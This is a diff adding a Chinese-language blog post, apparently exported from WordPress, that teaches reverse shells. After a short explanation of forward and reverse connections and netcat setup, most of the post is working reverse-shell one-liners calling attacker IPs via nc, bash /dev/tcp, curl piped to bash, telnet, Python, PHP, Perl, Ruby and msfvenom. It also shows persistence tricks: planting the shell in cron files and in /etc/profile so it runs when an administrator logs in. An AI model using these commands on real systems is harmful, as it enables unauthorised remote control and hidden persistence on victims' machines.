@@ -1,0 +1,124 @@
+{
+  "title": "反弹shell",
+  "date": "2025-01-20T17:54:02+08:00",
+  "lastmod": "2025-05-07T23:46:08+08:00",
+  "draft": false,
+  "url": "/2025/01/20/反弹shell/",
+  "wordpress_id": 204,
+  "wordpress_source": "https://sun1028.top/2025/01/20/%e5%8f%8d%e5%bc%b9shell/",
+  "description": "正向连接？反向连接？ 正向连接 假设我们攻击了一台机器，打开了该机器的一个端口，攻击者在自己的机器去连接目标机 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">正向连接？反向连接？</h1>
+<h3 class="wp-block-heading">正向连接</h3>
+<p class="wp-block-paragraph">假设我们攻击了一台机器，打开了该机器的一个端口，攻击者在自己的机器去连接目标机器（目标ip：目标机器端口），这是比较常规的形式，我们叫做正向连接。远程桌面、web服务、ssh、telnet等等都是正向连接。</p>
+<h2 class="wp-block-heading">反向连接</h2>
+<p class="wp-block-paragraph">就是攻击者指定服务端，受害者主机主动连接攻击者的服务端程序。(目标机主动连接)</p>
+<h2 class="wp-block-heading">什么是shell？</h2>
+<p class="wp-block-paragraph">Shell 是一种特殊的用户界面，用于与操作系统内核进行交互，它提供了一个命令行解释器环境，用户通过输入文本命令，由 Shell 将这些命令翻译给操作系统内核执行，并将内核的执行结果反馈给用户。(是一个用户界面，用于访问操作系统的服务)</p>
+<h2 class="wp-block-heading">什么是反弹shell？</h2>
+<p class="wp-block-paragraph">反弹 shell 是指目标主机主动向攻击者的主机发起连接，然后攻击者利用这个连接与目标主机进行交互。与之相对的是绑定 shell，它是在目标主机上开放一个监听端口，攻击者直接连接这个端口。</p>
+<p class="wp-block-paragraph">反弹 Shell 是一种黑客常用的攻击手段，也是在安全测试中用于获取目标系统控制权限的一种方法，它指的是在目标服务器上运行特定的代码，使目标服务器主动建立一个与攻击者控制的主机之间的反向连接，将目标服务器的 Shell 环境反弹给攻击者，从而让攻击者能够在远程控制目标服务器。</p>
+<h2 class="wp-block-heading">反弹shell原理</h2>
+<p class="wp-block-paragraph">通常情况下，网络中的服务大多是客户端主动连接服务器端的模式。而反弹 Shell 打破了这种常规，是目标服务器（被攻击方）主动发起连接到攻击者控制的服务器（攻击方），将自身的 Shell 环境通过这个连接发送过去。攻击者的服务器监听特定端口，一旦目标服务器连接过来，就可以建立起一个双向通信通道，攻击者就能像在目标服务器本地一样执行命令。</p>
+<p class="wp-block-paragraph"><strong>攻击者监听</strong>：攻击者在自己的机器上打开一个监听端口，等待目标主机连接。</p>
+<p class="wp-block-paragraph"><strong>目标主机发起连接</strong>：通过漏洞利用或命令注入，攻击者让目标主机执行一条指令，这条指令会主动连接攻击者的 IP 和端口。 (关键)</p>
+<p class="wp-block-paragraph"><strong>建立通信通道</strong>：连接成功后，目标主机将自己的命令行输入输出通过这个通道传递给攻击者。 攻击者执行命令：攻击者通过这个通道直接操作目标主机。</p>
+<h2 class="wp-block-heading">什么情况下进行反弹shell</h2>
+<p class="wp-block-paragraph">•目标机因防火墙受限，目标机器只能发送请求，不能接收请求。(有防火墙限制入站流量，反弹 shell 利用目标主机主动发起出站连接，而防火墙通常不会限制出站流量)</p>
+<p class="wp-block-paragraph">•目标机端口被占用。</p>
+<p class="wp-block-paragraph">•目标机位于局域网，或IP会动态变化，攻击机无法直接连接。</p>
+<p class="wp-block-paragraph">•对于病毒，木马，受害者什么时候能中招，对方的网络环境是什么样的，什么时候开关机，都是未知的。</p>
+<h2 class="wp-block-heading">反弹shell的方法</h2>
+<h3 class="wp-block-heading">利用netcat反弹</h3>
+<h4 class="wp-block-heading">Netcat是什么？</h4>
+<p class="wp-block-paragraph">  Netcat 是一款简单的Unix工具，使用UDP和TCP协议，被称为网络工具中的”瑞士军刀”。它是一个可靠的容易被其他程序所启用的后台操作工具，同时它也被用作网络的测试工具或黑客工具。 使用它你可以轻易的建立任何连接。</p>
+<h4 class="wp-block-heading">Netcat安装</h4>
+<p class="wp-block-paragraph">Linux中自带，cebtos7中使用yum安装，windows自行搜索安装</p>
+<h5 class="wp-block-heading">1.安装依赖</h5>
+<pre class="wp-block-preformatted">sudo yum install glibc*</pre>
+<h5 class="wp-block-heading">1.2安装Netcat</h5>
+<p class="wp-block-paragraph">依次输入一下命令</p>
+<pre class="wp-block-preformatted">wget https://sourceforge.NET/projects/netcat/files/netcat/0.7.1/netcat-0.7.1.tar.gz<br/>tar -zxvf netcat-0.7.1.tar.gz -C /usr/local<br/>cd /usr/local/netcat-0.7.1<br/>./configure<br/>make &amp;&amp; make install</pre>
+<h5 class="wp-block-heading">1.3配置环境变量</h5>
+<pre class="wp-block-preformatted">vi /etc/profile</pre>
+<p class="wp-block-paragraph">输入：</p>
+<pre class="wp-block-preformatted">export NETCAT_HOME=/usr/local/netcat-0.7.1<br/>export PATH=$PATH:$NETCAT_HOME/bin</pre>
+<h5 class="wp-block-heading">1.4测试</h5>
+<p class="wp-block-paragraph">输入</p>
+<pre class="wp-block-preformatted">nc -h</pre>
+<p class="wp-block-paragraph">看是否安装成功</p>
+<h4 class="wp-block-heading">参数 介绍</h4>
+<pre class="wp-block-preformatted">-h 查看帮助信息。  <br/>​<br/>-l 监听模式，等待其他计算机连接。  <br/>​<br/>-p 指定监听的端口号。  <br/>​<br/>-u 使用UDP协议。  <br/>​<br/>-v 输出详细信息，如建立连接时显示IP地址和端口号。  <br/>​<br/>-n 不使用DNS查找，使用IP地址进行连接。  <br/>​<br/>-z 将输入/输出功能关闭，进行端口扫描。  <br/>​<br/>-s 指定本地的IP地址。 <br/>​<br/> -e 在连接建立后，将标准输入和输出重定向到一个指定的程序或脚本中。 <br/>​<br/> -w 设置超时时间，等待连接或数据的时间。  <br/>​<br/>-c 发送指定字节数的数据后关闭连接。 <br/>​<br/> -i 设置发送数据的时间间隔。  <br/>​<br/>-q 设置程序退出前的最大延迟时间。  <br/>​<br/>-k 启用TCP保持活动状态。  <br/>​<br/>-r 设置随机本地端口号。  <br/>​<br/>-t 以telnet形式应答。</pre>
+<h4 class="wp-block-heading">反弹shell</h4>
+<p class="wp-block-paragraph"><strong>攻击机开启本地监听：</strong></p>
+<pre class="wp-block-preformatted">nc -lvvp 2333</pre>
+<p class="wp-block-paragraph">目标机主动连接</p>
+<pre class="wp-block-preformatted">netcat 121.xxx.xxx.xxx 11451 -e /bin/bash<br/># nc &lt;攻击机IP&gt; &lt;攻击机监听的端口&gt; -e /bin/bash</pre>
+<h3 class="wp-block-heading">利用bash反弹</h3>
+<p class="wp-block-paragraph"><strong>攻击机开启本地监听：</strong></p>
+<pre class="wp-block-preformatted">nc -lvvp 11451</pre>
+<p class="wp-block-paragraph"><strong>目标机主动连接攻击机：</strong></p>
+<pre class="wp-block-preformatted">bash -i &gt;&amp; /dev/tcp/121.xxx.xxx.xxx/11451 0&gt;&amp;1<br/>bash -c 'bash -i &gt;&amp; /dev/tcp/121.xxx.xxx.xxx/11451 0&gt;&amp;1'</pre>
+<p class="wp-block-paragraph">Bash反弹一句完整的解读过程就是：</p>
+<p class="wp-block-paragraph">Bash产生了一个交互环境和本地主机主动发起与攻击机2333端口建立的连接（即TCP 2333会话连接）相结合，然后在重定向个TCP 2333会话连接，最后将用户键盘输入与用户标准输出相结合再次重定向给一个标准的输出，即得到一个Bash反弹环境。</p>
+<h3 class="wp-block-heading">Curl配合Bash反弹shell</h3>
+<p class="wp-block-paragraph">在攻击者的web目录里面创建一个index.php或者inde.html文件，内容如下：</p>
+<pre class="wp-block-preformatted">bash -i &gt;&amp; /dev/tcp/121.xxx.xxx.xxx/11451 0&gt;&amp;1</pre>
+<p class="wp-block-paragraph">并开启11451端口的监听。</p>
+<p class="wp-block-paragraph">然后再目标机上执行如下，即可反弹shell：</p>
+<pre class="wp-block-preformatted">curl 121.xxx.xxx.xxx|bash</pre>
+<h3 class="wp-block-heading">将反弹shell的命令写入定时任务</h3>
+<p class="wp-block-paragraph">我们可以在目标主机的定时任务文件中写入一个反弹shell的脚本，但是前提是我们必须要知道目标主机当前的用户名是哪个。因为我们的反弹shell命令是要写在 /var/spool/cron/[crontabs]/ 内的，所以必须要知道远程主机当前的用户名。否则就不能生效。</p>
+<p class="wp-block-paragraph">比如，当前用户名为root，我们就要将下面内容写入到 /var/spool/cron/root 中。(centos系列主机)</p>
+<p class="wp-block-paragraph">比如，当前用户名为root，我们就要将下面内容写入到 /var/spool/cron/crontabs/root 中。(Debian/Ubuntu系列主机)</p>
+<pre class="wp-block-preformatted">*/1  *  *  *  *   /bin/bash -i&gt;&amp;/dev/tcp/121.xxx.xxx.xxx/11451 0&gt;&amp;1<br/>​<br/>#每隔一分钟，向121.xxx.xxx.xxx的11451号端口发送shell</pre>
+<h3 class="wp-block-heading">将反弹shell的命令写入/etc/profile文件</h3>
+<p class="wp-block-paragraph">将以下反弹shell的命写入/etc/profile文件中，/etc/profile中的内容会在用户打开bash窗口时执行。 当目标主机管理员远程连接该主机时，就会执行该命令，成功获得目标机的shell</p>
+<pre class="wp-block-preformatted">/bin/bash -i &gt;&amp; /dev/tcp/47.xxx.xxx.72/2333 0&gt;&amp;1 &amp;<br/>​<br/># 最后面那个&amp;为的是防止管理员无法输入命令</pre>
+<h3 class="wp-block-heading">利用Socat反弹shell</h3>
+<p class="wp-block-paragraph">Socat是Linux 下一个多功能的网络工具，名字来由是”Socket CAT”，因此可以看出它是基于socket的，其功能与netcat类似，不过据说可以看做netcat的加强版，事实上的确也是如此。我这里只简单的介绍下怎么使用它开启监听和反弹shell，其他详细内容可以参见这里：<a href="http://brieflyx.me/2015/linux-tools/socat-introduction/">http://brieflyx.me/2015/linux-tools/socat-introduction/</a> Ubuntu上可以直接sudo apt-get install socat 利用Telnet反弹shell</p>
+<p class="wp-block-paragraph">当nc和/dev/tcp不可用，且目标主机和攻击机上支持Telnet服务时，我们可以使用Telnet反弹shell。 方法一</p>
+<p class="wp-block-paragraph">攻击机开启本地监听：</p>
+<pre class="wp-block-preformatted">nc -lvvp 2333</pre>
+<p class="wp-block-paragraph">目标机主动连接攻击机：</p>
+<pre class="wp-block-preformatted">mknod a p; telnet 47.xxx.xxx.72 2333 0&lt;a | /bin/bash 1&gt;a</pre>
+<p class="wp-block-paragraph">方法二</p>
+<p class="wp-block-paragraph">攻击机需要开启两个本地监听：</p>
+<pre class="wp-block-preformatted">nc -lvvp 2333<br/>nc -lvvp 4000</pre>
+<p class="wp-block-paragraph">目标机主动连接攻击机：</p>
+<pre class="wp-block-preformatted">telnet 47.101.57.72 2333 | /bin/bash | telnet 47.101.57.72 4000</pre>
+<h3 class="wp-block-heading">各种脚本反弹shell</h3>
+<h4 class="wp-block-heading">Python 脚本反弹shell</h4>
+<p class="wp-block-paragraph">攻击端开启端口监听</p>
+<pre class="wp-block-preformatted">nc -lvvp 4444 </pre>
+<p class="wp-block-paragraph">目标主机脚本连接攻击机</p>
+<pre class="wp-block-preformatted">python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("47.xxx.xxx.72",2333));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'</pre>
+<h4 class="wp-block-heading">php 脚本反弹shell</h4>
+<p class="wp-block-paragraph">攻击端开启端口监听</p>
+<pre class="wp-block-preformatted">nc -lvvp 4444 </pre>
+<p class="wp-block-paragraph">目标主机脚本连接攻击机</p>
+<pre class="wp-block-preformatted">php -r '$sock=fsockopen("47.xxx.xxx.72",2333);exec("/bin/sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");'</pre>
+<h4 class="wp-block-heading">Perl 脚本反弹shell</h4>
+<p class="wp-block-paragraph">攻击端开启端口监听</p>
+<pre class="wp-block-preformatted">nc -lvvp 4444 </pre>
+<p class="wp-block-paragraph">目标主机脚本连接攻击机</p>
+<pre class="wp-block-preformatted">perl -e 'use Socket;$i="47.101.57.72";$p=2333;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,"&gt;&amp;S");open(STDOUT,"&gt;&amp;S");open(STDERR,"&gt;&amp;S");exec("/bin/sh -i");};'</pre>
+<h4 class="wp-block-heading">Ruby脚本反弹shell</h4>
+<pre class="wp-block-preformatted">nc -lvvp 4444 </pre>
+<p class="wp-block-paragraph">目标主机脚本连接攻击机</p>
+<pre class="wp-block-preformatted">ruby -rsocket -e 'c=TCPSocket.new("47.xxx.xxx.72","2333");while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'<br/>或<br/>ruby -rsocket -e 'exit if fork;c=TCPSocket.new("47.xxx.xxx.72","2333");while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'</pre>
+<h4 class="wp-block-heading">使用Metasploit生成反弹shell</h4>
+<p class="wp-block-paragraph">直接可以使用 msfvenom -l 结合关键字过滤（如cmd/unix/reverse），列出我们需要生成的各类反弹shell一句话的payload：</p>
+<pre class="wp-block-preformatted">msfvenom -l payloads | grep 'cmd/unix/reverse'<br/>​<br/>msfvenom -p cmd/unix/reverse_python LHOST=121.xxx.xxx.xxx LPORT=11451 -f raw</pre>
+<h3 class="wp-block-heading">记一次反弹shell</h3>
+<p class="wp-block-paragraph">如果连接不上，记得看安全组和防火墙，可尝试关闭防火墙</p>
+<h3 class="wp-block-heading">命令在线网址</h3>
+<figure class="wp-block-embed"><div class="wp-block-embed__wrapper">
+https://www.revshells.com
+</div></figure>
+
